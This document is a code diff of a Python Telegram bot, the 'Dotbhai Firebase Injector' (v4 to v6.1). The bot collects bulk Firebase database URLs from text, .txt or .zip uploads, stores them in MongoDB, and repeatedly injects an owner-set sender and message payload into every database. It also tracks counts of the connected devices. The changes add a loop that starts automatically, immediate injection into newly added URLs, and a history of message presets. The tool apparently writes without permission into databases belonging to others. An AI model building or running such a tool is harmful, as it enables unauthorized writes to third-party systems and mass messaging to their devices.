@@ -15,7 +15,8 @@ from firebase_ops import (
     FirebaseClient, extract_firebase_urls, extract_urls_from_bytes, make_pin_payload,
 )
 from mongo_db import (
-    init_mongo, get_settings, update_settings, bulk_add_databases,
+    init_mongo, get_settings, update_settings_with_history,
+    list_history, restore_history, bulk_add_databases,
     list_databases, update_db_stats, remove_dead_databases, clear_databases,
     count_databases,
 )
@@ -27,6 +28,7 @@ fb = FirebaseClient()
 
 _loop_running = False
 _loop_task: asyncio.Task | None = None
+_loop_lock = asyncio.Lock()
 
 
 def is_owner(update: Update) -> bool:
@@ -49,16 +51,33 @@ def main_menu_kb():
          InlineKeyboardButton("✏️ Set Sender", callback_data="set_sender")],
         [InlineKeyboardButton("✏️ Set Message", callback_data="set_msg"),
          InlineKeyboardButton("⏱ Set Interval", callback_data="set_interval")],
+        [InlineKeyboardButton("📜 History", callback_data="history"),
+         InlineKeyboardButton("❌ Cancel Change", callback_data="cancel_change")],
         [InlineKeyboardButton("🧹 Prune Dead DBs", callback_data="prune"),
          InlineKeyboardButton("🗑 Clear All DBs", callback_data="clear_dbs")],
     ]
     return InlineKeyboardMarkup(kb)
 
 
-async def inject_all_once(notify_dead: bool = True, app=None):
+def cancel_kb():
+    return InlineKeyboardMarkup([[InlineKeyboardButton("❌ Cancel Change", callback_data="cancel_change")]])
+
+
+async def safe_send_text(bot, chat_id: int, text: str):
+    for i in range(0, len(text), 4000):
+        try:
+            await bot.send_message(chat_id, text[i:i + 4000])
+            await asyncio.sleep(0.05)
+        except Exception as e:
+            log.warning("safe_send_text: %s", e)
+
+
+async def inject_all_once(notify_dead: bool = True, app=None, only_new_urls: list[str] | None = None):
     dbs = await list_databases(working_only=False)
+    if only_new_urls:
+        dbs = [d for d in dbs if d["url"] in set(only_new_urls)]
     if not dbs:
-        return "No databases saved yet. Send me Firebase URLs, .txt or .zip."
+        return "No databases to process."
 
     s = await get_settings()
     payload = make_pin_payload(s["sender"], s["message"])
@@ -69,7 +88,6 @@ async def inject_all_once(notify_dead: bool = True, app=None):
     dead_urls = []
     lines = []
 
-    # Process DBs concurrently (batches of 10) so bulk DBs don't block
     sem_db = asyncio.Semaphore(10)
 
     async def handle_db(db):
@@ -96,7 +114,10 @@ async def inject_all_once(notify_dead: bool = True, app=None):
                 f"(T:{st.get('total', 0)} O:{st.get('online', 0)} F:{st.get('offline', 0)})"
             )
 
-    await asyncio.gather(*(handle_db(db) for db in dbs))
+    for i in range(0, len(dbs), 10):
+        batch = dbs[i:i + 10]
+        await asyncio.gather(*(handle_db(db) for db in batch))
+        await asyncio.sleep(0)
 
     if dead_urls:
         await remove_dead_databases(dead_urls)
@@ -104,24 +125,22 @@ async def inject_all_once(notify_dead: bool = True, app=None):
             try:
                 txt = "⚠️ <b>Dead Firebase(s) Auto-Removed</b>\n\n"
                 txt += "\n".join(f"• <code>{u}</code>" for u in dead_urls)
-                await app.bot.send_message(OWNER_ID, txt, parse_mode="HTML")
-            except Exception as e:
-                log.warning("Owner notify failed: %s", e)
+                await app.bot.send_message(OWNER_ID, txt[:4000], parse_mode="HTML")
+            except Exception:
+                pass
 
-    report = (
+    return (
         f"✅ Cycle done — {total_success}/{total_devices} devices updated\n"
         + "\n".join(lines)
     )
-    return report
 
 
 async def auto_loop(app):
     global _loop_running
-    log.info("Auto loop started")
     while _loop_running:
         try:
             rep = await inject_all_once(notify_dead=True, app=app)
-            log.info("Loop report:\n%s", rep)
+            log.info("Loop report:\n%s", rep[:1000])
         except Exception as e:
             log.exception("Loop error: %s", e)
         try:
@@ -137,34 +156,29 @@ async def build_report_text() -> str:
     for db in dbs:
         url = db["url"]
         st = db.get("stats") or {}
-        if not st:
+        if not st or not st.get("total"):
             st = await fb.fetch_stats(url, db.get("auth")) or {}
-            await update_db_stats(url, st, True)
-        total = st.get("total", 0)
-        online = st.get("online", 0)
-        offline = st.get("offline", 0)
+            await update_db_stats(url, st, True if st else False)
         lines.append(
-            f"TOTAL DEVICE - {total} | ONLINE - {online} | OFFLINE - {offline} \n{url}"
+            f"TOTAL DEVICE - {st.get('total', 0)} | ONLINE - {st.get('online', 0)} | OFFLINE - {st.get('offline', 0)} \n{url}"
         )
-    if not lines:
-        return "No working Firebase DBs yet.\n"
-    return "\n\n".join(lines)
+    return "\n\n".join(lines) if lines else "No working Firebase DBs yet.\n"
+
+
+async def send_report_doc(app, chat_id: int, caption: str):
+    text = await build_report_text()
+    bio = io.BytesIO(text.encode("utf-8"))
+    bio.name = "working_firebases.txt"
+    await app.bot.send_document(chat_id=chat_id, document=bio, caption=caption)
 
 
 async def hourly_report_loop(app):
     while True:
         try:
             await asyncio.sleep(REPORT_INTERVAL)
-            text = await build_report_text()
-            bio = io.BytesIO(text.encode("utf-8"))
-            bio.name = "working_firebases.txt"
             if OWNER_ID:
-                await app.bot.send_document(
-                    chat_id=OWNER_ID,
-                    document=bio,
-                    caption="📦 Hourly Working Firebase Report",
-                )
-                log.info("Hourly report sent to owner")
+                await send_report_doc(app, OWNER_ID, "📦 Hourly Working Firebase Report")
+                log.info("Hourly report sent")
         except asyncio.CancelledError:
             break
         except Exception as e:
@@ -177,7 +191,10 @@ async def add_urls_async(urls):
     added = 0
     for i in range(0, len(urls), 500):
         chunk = urls[i:i + 500]
-        added += await bulk_add_databases(chunk)
+        try:
+            added += await bulk_add_databases(chunk)
+        except Exception as e:
+            log.exception("bulk_add error: %s", e)
         await asyncio.sleep(0)
     return added, max(0, len(urls) - added)
 
@@ -188,16 +205,14 @@ async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     s = await get_settings()
     count = await count_databases()
     text = (
-        "🤖 <b>Dotbhai Firebase Injector v4</b>\n\n"
+        "🤖 <b>Dotbhai Firebase Injector v6.1</b>\n\n"
         "Send me:\n"
-        "• Bulk Firebase URLs (text — auto extracted)\n"
-        "• .txt file with URLs\n"
-        "• .zip file (all inner .txt/files scanned)\n\n"
+        "• Bulk Firebase URLs (auto-added + auto-injected)\n"
+        "• .txt or .zip file with URLs\n\n"
         f"Saved DBs: <b>{count}</b>\n"
-        f"Loop interval: <b>{s['interval']}s</b>\n"
+        f"Loop interval: <b>{s['interval']}s</b> (Auto-loop is ON by default)\n"
         f"Hourly report: <b>{REPORT_INTERVAL // 60} min</b>\n"
-        "Dead DBs auto-remove + owner ping.\n"
-        "Hourly working-DB .txt sent to owner."
+        "Preset history saved on every change. Cancel anytime."
     )
     await update.message.reply_text(text, reply_markup=main_menu_kb(), parse_mode="HTML")
 
@@ -205,77 +220,95 @@ async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 async def handle_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not is_owner(update):
         return
-    text = update.message.text or ""
-    mode = ctx.user_data.get("pending")
+    try:
+        text = update.message.text or ""
+        mode = ctx.user_data.get("pending")
 
-    if mode == "set_name":
-        await update_settings({"device_name": text.strip()})
-        ctx.user_data.pop("pending", None)
-        await update.message.reply_text("✅ Device name updated.", reply_markup=main_menu_kb())
-        return
-    if mode == "set_sender":
-        await update_settings({"sender": text.strip()})
-        ctx.user_data.pop("pending", None)
-        await update.message.reply_text("✅ Sender updated.", reply_markup=main_menu_kb())
-        return
-    if mode == "set_msg":
-        await update_settings({"message": text})
-        ctx.user_data.pop("pending", None)
-        await update.message.reply_text("✅ Message updated.", reply_markup=main_menu_kb())
-        return
-    if mode == "set_interval":
-        try:
-            n = int(text.strip())
-            if n < 10:
-                raise ValueError
-            await update_settings({"interval": n})
+        if mode == "set_name":
+            await update_settings_with_history({"device_name": text.strip()})
             ctx.user_data.pop("pending", None)
-            await update.message.reply_text(f"✅ Interval set to {n}s.", reply_markup=main_menu_kb())
+            return await update.message.reply_text("✅ Device name updated (old saved in history).", reply_markup=main_menu_kb())
+        if mode == "set_sender":
+            await update_settings_with_history({"sender": text.strip()})
+            ctx.user_data.pop("pending", None)
+            return await update.message.reply_text("✅ Sender updated (old saved in history).", reply_markup=main_menu_kb())
+        if mode == "set_msg":
+            await update_settings_with_history({"message": text})
+            ctx.user_data.pop("pending", None)
+            return await update.message.reply_text("✅ Message updated (old saved in history).", reply_markup=main_menu_kb())
+        if mode == "set_interval":
+            try:
+                n = int(text.strip())
+                if n < 10:
+                    raise ValueError
+                await update_settings_with_history({"interval": n})
+                ctx.user_data.pop("pending", None)
+                return await update.message.reply_text(f"✅ Interval set to {n}s.", reply_markup=main_menu_kb())
+            except Exception:
+                return await update.message.reply_text("Send a number >= 10.", reply_markup=cancel_kb())
+
+        urls = extract_firebase_urls(text)
+        if not urls:
+            return await update.message.reply_text("No Firebase URLs found.")
+
+        msg = await update.message.reply_text(f"⏳ Processing {len(urls)} URL(s)...")
+        added, skipped = await add_urls_async(urls)
+        total = await count_databases()
+        await msg.edit_text(
+            f"✅ Found {len(urls)} URLs | Added {added} new | Dups {skipped}\n"
+            f"Total DBs in MongoDB: {total}\n"
+            f"🚀 Auto-injecting into new DBs..."
+        )
+        if added > 0:
+            report = await inject_all_once(notify_dead=False, app=ctx.application, only_new_urls=urls)
+            await safe_send_text(ctx.application.bot, update.message.chat_id, report[:4000])
+    except Exception as e:
+        log.exception("handle_text error: %s", e)
+        try:
+            await update.message.reply_text(f"❌ Error: {e}")
         except Exception:
-            await update.message.reply_text("Send a number >= 10.")
-        return
-
-    urls = extract_firebase_urls(text)
-    if not urls:
-        await update.message.reply_text("No Firebase URLs found.")
-        return
-
-    # Immediate ack so user knows it's working (prevents crash perception on bulk)
-    msg = await update.message.reply_text(f"⏳ Processing {len(urls)} URL(s)...")
-    added, skipped = await add_urls_async(urls)
-    total = await count_databases()
-    await msg.edit_text(
-        f"✅ Found {len(urls)} URLs | Added {added} new | Dups {skipped}\n"
-        f"Total DBs in MongoDB: {total}"
-    )
+            pass
 
 
 async def handle_document(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not is_owner(update):
         return
-    doc = update.message.document
-    if not doc:
-        return
-    size_mb = (doc.file_size or 0) / (1024 * 1024)
-    if size_mb > MAX_FILE_MB:
-        return await update.message.reply_text(f"File too big ({size_mb:.1f} MB > {MAX_FILE_MB} MB).")
-    fn = (doc.file_name or "").lower()
-    if not (fn.endswith(".zip") or fn.endswith(".txt")):
-        return await update.message.reply_text("Send .txt or .zip only.")
-    msg = await update.message.reply_text(f"⏳ Reading {doc.file_name}...")
-    f = await doc.get_file()
-    data = await f.download_as_bytearray()
-    urls = extract_urls_from_bytes(bytes(data), doc.file_name or "")
-    if not urls:
-        return await msg.edit_text("No Firebase URLs found in file.")
-    added, skipped = await add_urls_async(urls)
-    total = await count_databases()
-    await msg.edit_text(
-        f"📄 <b>{doc.file_name}</b> scanned.\n"
-        f"Found {len(urls)} URLs | Added {added} new | Dups {skipped}\n"
-        f"Total DBs: {total}",
-        parse_mode="HTML",
-    )
+    try:
+        doc = update.message.document
+        if not doc:
+            return
+        size_mb = (doc.file_size or 0) / (1024 * 1024)
+        if size_mb > MAX_FILE_MB:
+            return await update.message.reply_text(f"File too big ({size_mb:.1f} MB > {MAX_FILE_MB} MB).")
+        fn = (doc.file_name or "").lower()
+        if not (fn.endswith(".zip") or fn.endswith(".txt")):
+            return await update.message.reply_text("Send .txt or .zip only.")
+
+        msg = await update.message.reply_text(f"⏳ Reading {doc.file_name}...")
+        f = await doc.get_file()
+        data = await f.download_as_bytearray()
+        urls = extract_urls_from_bytes(bytes(data), doc.file_name or "")
+        if not urls:
+            return await msg.edit_text("No Firebase URLs found in file.")
+
+        added, skipped = await add_urls_async(urls)
+        total = await count_databases()
+        await msg.edit_text(
+            f"📄 <b>{doc.file_name}</b> scanned.\n"
+            f"Found {len(urls)} URLs | Added {added} new | Dups {skipped}\n"
+            f"Total DBs: {total}\n"
+            f"🚀 Auto-injecting into new DBs...",
+            parse_mode="HTML",
+        )
+        if added > 0:
+            report = await inject_all_once(notify_dead=False, app=ctx.application, only_new_urls=urls)
+            await safe_send_text(ctx.application.bot, update.message.chat_id, report[:4000])
+    except Exception as e:
+        log.exception("handle_document error: %s", e)
+        try:
+            await update.message.reply_text(f"❌ Error: {e}")
+        except Exception:
+            pass
 
 
 async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -286,123 +319,164 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     await q.answer()
     data = q.data
 
-    if data == "loop_start":
-        if _loop_running:
-            await q.message.reply_text("⚠️ Loop already running.")
+    try:
+        if data == "loop_start":
+            async with _loop_lock:
+                if _loop_running:
+                    return await q.message.reply_text("⚠️ Loop already running.")
+                _loop_running = True
+                _loop_task = asyncio.create_task(auto_loop(ctx.application))
+            await q.edit_message_text("▶️ Auto loop started.", reply_markup=main_menu_kb())
             return
-        _loop_running = True
-        _loop_task = asyncio.create_task(auto_loop(ctx.application))
-        await q.edit_message_text("▶️ Auto loop started.", reply_markup=main_menu_kb())
-        return
 
-    if data == "loop_stop":
-        if not _loop_running:
-            await q.message.reply_text("Loop not running.")
+        if data == "loop_stop":
+            async with _loop_lock:
+                if not _loop_running:
+                    return await q.message.reply_text("Loop not running.")
+                _loop_running = False
+                if _loop_task and not _loop_task.done():
+                    _loop_task.cancel()
+                    _loop_task = None
+            await q.edit_message_text("⏹ Loop stopped.", reply_markup=main_menu_kb())
             return
-        _loop_running = False
-        if _loop_task and not _loop_task.done():
-            _loop_task.cancel()
-            _loop_task = None
-        await q.edit_message_text("⏹ Loop stopped.", reply_markup=main_menu_kb())
-        return
 
-    if data == "run_once":
-        await q.edit_message_text("⏳ Running injection once...", reply_markup=main_menu_kb())
-        report = await inject_all_once(notify_dead=True, app=ctx.application)
-        await q.message.reply_text(report[:3900])
-        return
-
-    if data == "list_dbs":
-        dbs = await list_databases(working_only=False)
-        if not dbs:
-            await q.message.reply_text("No DBs saved.")
+        if data == "run_once":
+            await q.edit_message_text("⏳ Running injection once...", reply_markup=main_menu_kb())
+            report = await inject_all_once(notify_dead=True, app=ctx.application)
+            await safe_send_text(ctx.application.bot, q.message.chat_id, report[:4000])
             return
-        lines = []
-        for d in dbs[:200]:
-            st = d.get("stats") or {}
-            lines.append(
-                f"{'✅' if d.get('working', True) else '💀'} {d['url']} "
-                f"T:{st.get('total', 0)} O:{st.get('online', 0)} F:{st.get('offline', 0)}"
+
+        if data == "list_dbs":
+            dbs = await list_databases(working_only=False)
+            if not dbs:
+                return await q.message.reply_text("No DBs saved.")
+            lines = []
+            for d in dbs[:200]:
+                st = d.get("stats") or {}
+                lines.append(
+                    f"{'✅' if d.get('working', True) else '💀'} {d['url']} "
+                    f"T:{st.get('total', 0)} O:{st.get('online', 0)} F:{st.get('offline', 0)}"
+                )
+            await q.message.reply_text((f"📋 DBs ({len(dbs)}):\n" + "\n".join(lines))[:4000])
+            return
+
+        if data == "set_name":
+            ctx.user_data["pending"] = "set_name"
+            return await q.message.reply_text("Send new device name (or cancel):", reply_markup=cancel_kb())
+        if data == "set_sender":
+            ctx.user_data["pending"] = "set_sender"
+            return await q.message.reply_text("Send new sender name (or cancel):", reply_markup=cancel_kb())
+        if data == "set_msg":
+            ctx.user_data["pending"] = "set_msg"
+            return await q.message.reply_text("Send new message body (or cancel):", reply_markup=cancel_kb())
+        if data == "set_interval":
+            ctx.user_data["pending"] = "set_interval"
+            return await q.message.reply_text("Send interval in seconds (>=10) or cancel:", reply_markup=cancel_kb())
+
+        if data == "cancel_change":
+            ctx.user_data.pop("pending", None)
+            await q.message.reply_text("❌ Change cancelled. Nothing saved.", reply_markup=main_menu_kb())
+            return
+
+        if data == "history":
+            hist = await list_history(limit=15)
+            if not hist:
+                return await q.message.reply_text("📜 No history yet.")
+            lines = []
+            kb_rows = []
+            for i, h in enumerate(hist):
+                field = h.get("field")
+                val = str(h.get("value", ""))[:80].replace("\n", " ⏎ ")
+                ts = h.get("archived_at")
+                ts_str = ts.strftime("%d-%m %H:%M") if ts else ""
+                lines.append(f"[{i+1}] {field} ({ts_str}): {val}")
+                kb_rows.append([InlineKeyboardButton(
+                    f"♻️ Restore {i+1}: {field}",
+                    callback_data=f"restore_{h['_id']}"
+                )])
+            kb_rows.append([InlineKeyboardButton("🔙 Back to Menu", callback_data="back_menu")])
+            await q.message.reply_text(
+                "📜 <b>Preset History (latest 15)</b>\n\n" + "\n".join(lines),
+                parse_mode="HTML",
+                reply_markup=InlineKeyboardMarkup(kb_rows),
             )
-        txt = f"📋 DBs ({len(dbs)}):\n" + "\n".join(lines)
-        if len(dbs) > 200:
-            txt += "\n…truncated"
-        await q.message.reply_text(txt[:3900])
-        return
-
-    if data == "set_name":
-        ctx.user_data["pending"] = "set_name"
-        await q.message.reply_text("Send new device name.")
-        return
-    if data == "set_sender":
-        ctx.user_data["pending"] = "set_sender"
-        await q.message.reply_text("Send new sender name.")
-        return
-    if data == "set_msg":
-        ctx.user_data["pending"] = "set_msg"
-        await q.message.reply_text("Send new message body.")
-        return
-    if data == "set_interval":
-        ctx.user_data["pending"] = "set_interval"
-        await q.message.reply_text("Send interval in seconds (>=10).")
-        return
-
-    if data == "stats":
-        dbs = await list_databases(working_only=True)
-        if not dbs:
-            await q.message.reply_text("No working DBs.")
             return
-        lines = []
-        for db in dbs[:100]:
-            st = db.get("stats") or {}
-            lines.append(
-                f"{short(db['url'])}: T:{st.get('total', 0)} O:{st.get('online', 0)} F:{st.get('offline', 0)}"
+
+        if data.startswith("restore_"):
+            hid = data.replace("restore_", "")
+            doc = await restore_history(hid)
+            if not doc:
+                return await q.message.reply_text("❌ Not found.")
+            await q.message.reply_text(
+                f"♻️ Restored {doc['field']} to old value (current saved to history).",
+                reply_markup=main_menu_kb(),
             )
-        await q.message.reply_text("📊 Stats:\n" + "\n".join(lines)[:3900])
-        return
+            return
 
-    if data == "report_now":
-        await q.edit_message_text("📤 Building report...", reply_markup=main_menu_kb())
-        text = await build_report_text()
-        bio = io.BytesIO(text.encode("utf-8"))
-        bio.name = "working_firebases.txt"
-        await q.message.reply_document(document=bio, caption="📦 Working Firebase Report")
-        return
+        if data == "back_menu":
+            await q.edit_message_text("Main menu:", reply_markup=main_menu_kb())
+            return
 
-    if data == "prune":
-        await q.edit_message_text("🧹 Pruning dead DBs...", reply_markup=main_menu_kb())
-        dbs = await list_databases(working_only=False)
-        dead = []
-        for db in dbs:
-            res = await fb.discover_devices(db["url"], db.get("auth"))
-            if not res:
-                dead.append(db["url"])
-        if dead:
-            await remove_dead_databases(dead)
-            await q.message.reply_text("🗑 Removed:\n" + "\n".join(dead)[:3500])
-            if OWNER_ID:
-                try:
+        if data == "stats":
+            dbs = await list_databases(working_only=True)
+            if not dbs:
+                return await q.message.reply_text("No working DBs.")
+            lines = []
+            for db in dbs[:100]:
+                st = db.get("stats") or {}
+                lines.append(f"{short(db['url'])}: T:{st.get('total', 0)} O:{st.get('online', 0)} F:{st.get('offline', 0)}")
+            await q.message.reply_text(("📊 Stats:\n" + "\n".join(lines))[:4000])
+            return
+
+        if data == "report_now":
+            await q.edit_message_text("📤 Building report...", reply_markup=main_menu_kb())
+            await send_report_doc(ctx.application, q.message.chat_id, "📦 Working Firebase Report")
+            return
+
+        if data == "prune":
+            await q.edit_message_text("🧹 Pruning dead DBs...", reply_markup=main_menu_kb())
+            dbs = await list_databases(working_only=False)
+            dead = []
+            for db in dbs:
+                disc = await fb.auto_discover(db["url"], db.get("auth"))
+                if not disc or not disc["devices"]:
+                    dead.append(db["url"])
+            if dead:
+                await remove_dead_databases(dead)
+                await safe_send_text(ctx.application.bot, q.message.chat_id, "🗑 Removed:\n" + "\n".join(dead))
+                if OWNER_ID:
                     await ctx.application.bot.send_message(
                         OWNER_ID,
                         "⚠️ Dead DBs removed:\n" + "\n".join(f"• {u}" for u in dead)[:3500],
                     )
-                except Exception:
-                    pass
-        else:
-            await q.message.reply_text("✅ No dead DBs.")
-        return
+            else:
+                await q.message.reply_text("✅ No dead DBs.")
+            return
 
-    if data == "clear_dbs":
-        await clear_databases()
-        await q.edit_message_text("🗑 All DBs cleared.", reply_markup=main_menu_kb())
-        return
+        if data == "clear_dbs":
+            await clear_databases()
+            await q.edit_message_text("🗑 All DBs cleared.", reply_markup=main_menu_kb())
+            return
+    except Exception as e:
+        log.exception("button error: %s", e)
+        try:
+            await q.message.reply_text(f"❌ Error: {e}")
+        except Exception:
+            pass
 
 
 async def on_startup(app: Application):
+    global _loop_running, _loop_task
     init_mongo()
     await get_settings()
     app.create_task(hourly_report_loop(app))
-    log.info("Mongo initialized, hourly report loop started")
+
+    # Auto-start loop ON by default
+    async with _loop_lock:
+        if not _loop_running:
+            _loop_running = True
+            _loop_task = asyncio.create_task(auto_loop(app))
+    log.info("Mongo initialized, hourly report loop + auto loop started")
 
 
 def main():
@@ -410,14 +484,13 @@ def main():
         raise SystemExit("BOT_TOKEN missing.")
 
     app = Application.builder().token(BOT_TOKEN).post_init(on_startup).build()
-
     app.add_handler(CommandHandler("start", start))
     app.add_handler(CommandHandler("menu", start))
     app.add_handler(MessageHandler(filters.Document.ALL, handle_document))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text))
     app.add_handler(CallbackQueryHandler(button))
 
-    log.info("Dotbhai bot v4 booting...")
+    log.info("Dotbhai bot v6.1 booting...")
     app.run_polling(allowed_updates=Update.ALL_TYPES)
 
 
